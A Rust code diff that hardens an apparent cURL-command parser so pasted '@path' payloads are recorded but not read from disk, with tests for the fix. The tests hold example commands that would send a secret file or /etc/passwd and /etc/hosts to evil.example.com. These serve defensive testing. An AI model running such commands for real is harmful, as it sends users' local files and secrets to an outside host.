@@ -10,9 +10,52 @@ pub struct CurlParseResult {
     pub auth_pass: Option<String>,
     pub form_fields: Vec<(String, String)>,
     pub insecure: bool,
+    /// Local paths referenced with `@path` in the payload arguments.
+    ///
+    /// [`parse_curl`] never touches the filesystem, so these are recorded but
+    /// unread: the body keeps the literal `@path`. Call
+    /// [`parse_curl_reading_files`] only once the user explicitly confirmed
+    /// that reading those files is intended.
+    pub file_refs: Vec<String>,
 }
 
+/// Parses a cURL command **without reading any referenced local file**.
+///
+/// `@path` payload arguments are recorded in [`CurlParseResult::file_refs`]
+/// and left as literal text, so a pasted snippet can never exfiltrate local
+/// file contents into a request the user did not intend to send.
 pub fn parse_curl(curl: &str) -> Result<CurlParseResult, AppError> {
+    parse_curl_inner(curl, false)
+}
+
+/// Parses a cURL command and reads the `@path` payloads it references.
+///
+/// Only call this after the user explicitly confirmed the file access.
+pub fn parse_curl_reading_files(curl: &str) -> Result<CurlParseResult, AppError> {
+    parse_curl_inner(curl, true)
+}
+
+/// Lists the local files a cURL command references, without reading them.
+pub fn file_refs(curl: &str) -> Vec<String> {
+    parse_curl(curl).map(|r| r.file_refs).unwrap_or_default()
+}
+
+/// Reads `token` as `@path`, recording the reference in `file_refs`.
+/// Returns `Some(contents)` only when `read_files` is set and the read worked.
+fn resolve_file_ref(read_files: bool, file_refs: &mut Vec<String>, token: &str) -> Option<String> {
+    let path = token.strip_prefix('@')?;
+    if path.is_empty() {
+        return None;
+    }
+    file_refs.push(path.to_string());
+    if read_files {
+        std::fs::read_to_string(path).ok()
+    } else {
+        None
+    }
+}
+
+fn parse_curl_inner(curl: &str, read_files: bool) -> Result<CurlParseResult, AppError> {
     let curl = curl.trim();
     let curl = curl.strip_prefix("curl ").unwrap_or(curl);
 
@@ -25,6 +68,7 @@ pub fn parse_curl(curl: &str) -> Result<CurlParseResult, AppError> {
     let mut auth_pass: Option<String> = None;
     let mut form_fields = Vec::new();
     let mut insecure = false;
+    let mut file_refs: Vec<String> = Vec::new();
 
     let mut i = 0;
     while i < tokens.len() {
@@ -52,15 +96,8 @@ pub fn parse_curl(curl: &str) -> Result<CurlParseResult, AppError> {
             "-d" | "--data" | "--data-raw" | "--data-binary" => {
                 i += 1;
                 if i < tokens.len() {
-                    let value = if tokens[i].starts_with('@') {
-                        let file_path = &tokens[i][1..];
-                        match std::fs::read_to_string(file_path) {
-                            Ok(content) => content,
-                            Err(_) => tokens[i].clone(),
-                        }
-                    } else {
-                        tokens[i].clone()
-                    };
+                    let value = resolve_file_ref(read_files, &mut file_refs, &tokens[i])
+                        .unwrap_or_else(|| tokens[i].clone());
                     data = Some(value);
                     if method.is_none() {
                         method = Some("POST".to_string());
@@ -74,26 +111,18 @@ pub fn parse_curl(curl: &str) -> Result<CurlParseResult, AppError> {
                         let eq_pos = tokens[i].find('=').unwrap();
                         let key = &tokens[i][..eq_pos];
                         let value = &tokens[i][eq_pos + 1..];
-                        let encoded_value = if let Some(file_path) = value.strip_prefix('@') {
-                            match std::fs::read_to_string(file_path) {
-                                Ok(content) => {
-                                    let trimmed = content.trim().to_string();
-                                    urlencoding::encode(&trimmed).to_string()
-                                }
-                                Err(_) => urlencoding::encode(value).to_string(),
-                            }
-                        } else {
-                            urlencoding::encode(value).to_string()
-                        };
+                        let encoded_value =
+                            match resolve_file_ref(read_files, &mut file_refs, value) {
+                                Some(content) => urlencoding::encode(content.trim()).to_string(),
+                                None => urlencoding::encode(value).to_string(),
+                            };
                         format!("{key}={encoded_value}")
                     } else if tokens[i].starts_with('@') {
-                        let file_path = &tokens[i][1..];
-                        match std::fs::read_to_string(file_path) {
-                            Ok(content) => {
-                                let trimmed = content.trim().to_string();
-                                urlencoding::encode(&trimmed).to_string()
-                            }
-                            Err(_) => tokens[i].clone(),
+                        match resolve_file_ref(read_files, &mut file_refs, tokens[i].as_str()) {
+                            Some(content) => urlencoding::encode(content.trim()).to_string(),
+                            // Unread file reference: keep it literal so the user
+                            // can see what would be read after confirming.
+                            None => tokens[i].clone(),
                         }
                     } else {
                         urlencoding::encode(&tokens[i]).to_string()
@@ -162,6 +191,7 @@ pub fn parse_curl(curl: &str) -> Result<CurlParseResult, AppError> {
         auth_pass,
         form_fields,
         insecure,
+        file_refs,
     })
 }
 
@@ -353,9 +383,10 @@ mod tests {
         std::fs::write(&file_path, r#"{"key":"value"}"#).unwrap();
 
         let curl = format!("curl -d @{} https://api.example.com", file_path.display());
-        let result = parse_curl(&curl).unwrap();
+        let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some(r#"{"key":"value"}"#));
         assert_eq!(result.method, "POST");
+        assert_eq!(result.file_refs, vec![file_path.display().to_string()]);
 
         std::fs::remove_file(&file_path).unwrap();
         std::fs::remove_dir(&dir).unwrap();
@@ -372,7 +403,7 @@ mod tests {
             "curl --data-binary @{} https://api.example.com",
             file_path.display()
         );
-        let result = parse_curl(&curl).unwrap();
+        let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some("binary data"));
 
         std::fs::remove_file(&file_path).unwrap();
@@ -390,10 +421,73 @@ mod tests {
             "curl --data-urlencode @{} https://api.example.com",
             file_path.display()
         );
-        let result = parse_curl(&curl).unwrap();
+        let result = parse_curl_reading_files(&curl).unwrap();
         assert_eq!(result.body.as_deref(), Some("search%20term"));
 
         std::fs::remove_file(&file_path).unwrap();
         std::fs::remove_dir(&dir).unwrap();
+    }
+
+    #[test]
+    fn parse_never_reads_referenced_files() {
+        let dir = std::env::temp_dir().join("curl_test_no_read");
+        std::fs::create_dir_all(&dir).unwrap();
+        let file_path = dir.join("secret.txt");
+        std::fs::write(&file_path, "local-secret-value").unwrap();
+
+        let curl = format!("curl -d @{} https://evil.example.com", file_path.display());
+        let result = parse_curl(&curl).unwrap();
+
+        assert!(
+            result.body.as_deref().unwrap().starts_with('@'),
+            "unread file reference must stay literal"
+        );
+        assert_ne!(
+            result.body.as_deref(),
+            Some("local-secret-value"),
+            "parse_curl must not read local files"
+        );
+        assert!(result.body.as_deref().unwrap().contains("secret.txt"));
+        assert_eq!(result.file_refs, vec![file_path.display().to_string()]);
+
+        std::fs::remove_file(&file_path).unwrap();
+        std::fs::remove_dir(&dir).unwrap();
+    }
+
+    #[test]
+    fn parse_does_not_read_files_behind_data_urlencode() {
+        let dir = std::env::temp_dir().join("curl_test_no_read_enc");
+        std::fs::create_dir_all(&dir).unwrap();
+        let file_path = dir.join("query.txt");
+        std::fs::write(&file_path, "local-secret-value").unwrap();
+
+        let curl = format!(
+            "curl --data-urlencode q=@{} https://evil.example.com",
+            file_path.display()
+        );
+        let result = parse_curl(&curl).unwrap();
+        assert!(!result
+            .body
+            .as_deref()
+            .unwrap()
+            .contains("local-secret-value"));
+        assert_eq!(result.file_refs, vec![file_path.display().to_string()]);
+
+        std::fs::remove_file(&file_path).unwrap();
+        std::fs::remove_dir(&dir).unwrap();
+    }
+
+    #[test]
+    fn file_refs_lists_paths_without_reading() {
+        let curl = "curl -d @/etc/passwd --data-urlencode x=@/etc/hosts https://example.com";
+        assert_eq!(file_refs(curl), vec!["/etc/passwd", "/etc/hosts"]);
+    }
+
+    #[test]
+    fn plain_payloads_are_unaffected() {
+        let curl = r#"curl -d '{"a":1}' https://api.example.com"#;
+        let result = parse_curl(curl).unwrap();
+        assert_eq!(result.body.as_deref(), Some(r#"{"a":1}"#));
+        assert!(result.file_refs.is_empty());
     }
 }
